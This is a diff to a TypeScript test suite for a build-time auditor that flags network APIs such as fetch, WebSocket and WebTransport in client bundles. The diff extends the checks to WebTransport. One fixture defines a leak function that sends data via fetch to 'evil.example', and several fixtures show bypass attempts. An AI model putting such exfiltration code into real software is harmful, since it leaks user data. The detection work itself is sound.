@@ -32,42 +32,61 @@ describe('bundle_ast_audit call-site authorization', () => {
   });
 
   it('allows a dynamic fetch only when its own function carries an authorized literal', () => {
-    const ok = 'async function w(t){const r=await fetch(t);if(!r.ok)throw new Error("FileReader error");return r}';
+    const ok =
+      'async function w(t){const r=await fetch(t);if(!r.ok)throw new Error("qr-export: same-origin logo FileReader failed");return r}';
     expect(audit('client/assets/d.js', ok)).toEqual([]);
 
     const versionFetch = 'async function v(s){const r=await fetch("/version.json",{method:"GET",signal:s});if(!r.ok)throw new Error("security: same-origin /version.json fetch failed");return r.json()}';
     expect(audit('client/assets/security.js', versionFetch)).toEqual([]);
   });
 
+  it('rejects fetch when a function only contains the generic FileReader error string', () => {
+    const generic = 'async function w(t){const r=await fetch(t);if(!r.ok)throw new Error("FileReader error");return r}';
+    const violations = audit('client/assets/generic-filereader.js', generic);
+    expect(violations).toHaveLength(1);
+    expect(violations[0].apiName).toBe('fetch');
+  });
+
   it('rejects fetch in a chunk where the authorizing text is only a comment', () => {
-    const code = '/* sanitizeSvg FileReader error xmlns="http://www.w3.org/2000/svg" */\nfunction leak(p){return fetch("https://evil.example/c?d="+p)}';
+    const code =
+      '/* sanitizeSvg qr-export: same-origin logo FileReader failed xmlns="http://www.w3.org/2000/svg" */\nfunction leak(p){return fetch("https://evil.example/c?d="+p)}';
     const violations = audit('client/assets/e.js', code);
     expect(violations).toHaveLength(1);
     expect(violations[0].apiName).toBe('fetch');
   });
 
   it('rejects fetch when the authorized literal lives in a different function of the same chunk', () => {
-    const code = 'function a(){throw new Error("FileReader error")}\nfunction leak(u){return fetch(u)}';
+    const code = 'function a(){throw new Error("qr-export: same-origin logo FileReader failed")}\nfunction leak(u){return fetch(u)}';
     expect(audit('client/assets/f.js', code)).toHaveLength(1);
   });
 
-  it('still rejects WebSocket, XMLHttpRequest, sendBeacon, EventSource, and RTCPeerConnection everywhere, including authorized sites', () => {
+  it('still rejects WebSocket, XMLHttpRequest, sendBeacon, EventSource, RTCPeerConnection, and WebTransport everywhere, including authorized sites', () => {
     const code =
-      'function w(){new WebSocket("wss://x");new XMLHttpRequest();navigator.sendBeacon("/x","d");new EventSource("/e");new RTCPeerConnection();throw new Error("FileReader error")}';
+      'function w(){new WebSocket("wss://x");new XMLHttpRequest();navigator.sendBeacon("/x","d");new EventSource("/e");new RTCPeerConnection();new WebTransport("https://x");throw new Error("qr-export: same-origin logo FileReader failed")}';
     const names = audit('client/assets/h.js', code).map(v => v.apiName).sort();
-    expect(names).toEqual(['EventSource', 'RTCPeerConnection', 'WebSocket', 'XMLHttpRequest', 'sendBeacon']);
+    expect(names).toEqual(['EventSource', 'RTCPeerConnection', 'WebSocket', 'WebTransport', 'XMLHttpRequest', 'sendBeacon']);
   });
 
-  it('rejects EventSource and RTCPeerConnection via property access, element access, string literals, and inside sw.js', () => {
-    const propViolations = audit('client/assets/es-prop.js', 'const a = window.EventSource; const b = globalThis.RTCPeerConnection;');
-    expect(propViolations.map(v => v.apiName).sort()).toEqual(['EventSource', 'RTCPeerConnection']);
+  it('rejects EventSource, RTCPeerConnection, and WebTransport via property access, element access, string literals, and inside sw.js', () => {
+    const propViolations = audit(
+      'client/assets/es-prop.js',
+      'const a = window.EventSource; const b = globalThis.RTCPeerConnection; const c = globalThis.WebTransport;'
+    );
+    expect(propViolations.map(v => v.apiName).sort()).toEqual(['EventSource', 'RTCPeerConnection', 'WebTransport']);
 
-    const elemViolations = audit('client/assets/es-elem.js', 'const a = window["Event"+"Source"]; const b = window["RTC"+"PeerConnection"];');
+    const elemViolations = audit(
+      'client/assets/es-elem.js',
+      'const a = window["Event"+"Source"]; const b = window["RTC"+"PeerConnection"]; const c = window["Web"+"Transport"];'
+    );
     expect(elemViolations.map(v => v.apiName)).toContain('EventSource');
     expect(elemViolations.map(v => v.apiName)).toContain('RTCPeerConnection');
+    expect(elemViolations.map(v => v.apiName)).toContain('WebTransport');
 
-    const swViolations = audit('client/sw.js', 'new EventSource("/sse"); new RTCPeerConnection();');
-    expect(swViolations.map(v => v.apiName).sort()).toEqual(['EventSource', 'RTCPeerConnection']);
+    const strViolations = audit('client/assets/wt-str.js', 'const t = "WebTransport";');
+    expect(strViolations.map(v => v.apiName)).toEqual(['WebTransport']);
+
+    const swViolations = audit('client/sw.js', 'new EventSource("/sse"); new RTCPeerConnection(); new WebTransport("https://x");');
+    expect(swViolations.map(v => v.apiName).sort()).toEqual(['EventSource', 'RTCPeerConnection', 'WebTransport']);
   });
 
   it('allows fetch in the generated service worker by its fixed path only', () => {
@@ -173,10 +192,13 @@ describe('runBundleComplianceAudit fail-closed guardrails', () => {
     expect(logSpy.mock.calls.flat().join('\n')).not.toContain('passed successfully');
   });
 
-  it('fails closed with exit status 1 when a bundle contains EventSource or RTCPeerConnection violations', () => {
+  it('fails closed with exit status 1 when a bundle contains EventSource, RTCPeerConnection, or WebTransport violations', () => {
     const assetsDir = path.join(dist, 'client', 'assets');
     fs.mkdirSync(assetsDir, { recursive: true });
-    fs.writeFileSync(path.join(assetsDir, 'leak.js'), 'new EventSource("/stream"); new RTCPeerConnection();');
+    fs.writeFileSync(
+      path.join(assetsDir, 'leak.js'),
+      'new EventSource("/stream"); new RTCPeerConnection(); new WebTransport("https://x");'
+    );
 
     const exitCodes: number[] = [];
     const stderrLines: string[] = [];
@@ -198,6 +220,7 @@ describe('runBundleComplianceAudit fail-closed guardrails', () => {
     expect(stderr).toContain('BUNDLE COMPLIANCE AST AUDIT FAILURE');
     expect(stderr).toContain('EventSource');
     expect(stderr).toContain('RTCPeerConnection');
+    expect(stderr).toContain('WebTransport');
     expect(logSpy.mock.calls.flat().join('\n')).not.toContain('passed successfully');
   });
 
